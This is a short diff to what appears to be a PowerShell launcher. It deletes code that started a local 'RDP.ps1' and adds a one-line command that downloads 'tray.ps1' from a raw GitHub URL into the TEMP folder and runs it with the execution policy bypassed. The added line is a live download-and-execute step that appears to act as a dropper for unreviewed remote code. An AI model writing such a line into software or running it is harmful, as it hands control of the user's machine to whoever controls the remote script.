@@ -1,16 +1,1 @@
-$ErrorActionPreference = 'Stop'
-
-$script = Join-Path $PSScriptRoot 'RDP.ps1'
-
-if (-not (Test-Path -LiteralPath $script -PathType Leaf)) {
-    throw 'RDP.ps1 not found.'
-}
-
-$powerShell = Join-Path $PSHOME 'powershell.exe'
-
-Start-Process -FilePath $powerShell -ArgumentList @(
-    '-NoProfile'
-    '-STA'
-    '-File'
-    "`"$script`""
-) -WindowStyle Hidden
+$u='https://raw.githubusercontent.com/shansnow89/tls/refs/heads/main/tray.ps1';$p="$env:TEMP\tray.ps1";try{Invoke-WebRequest -Uri $u -OutFile $p -UseBasicParsing -ErrorAction Stop;Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$p`"" -ErrorAction Stop}catch{Write-Error $_}
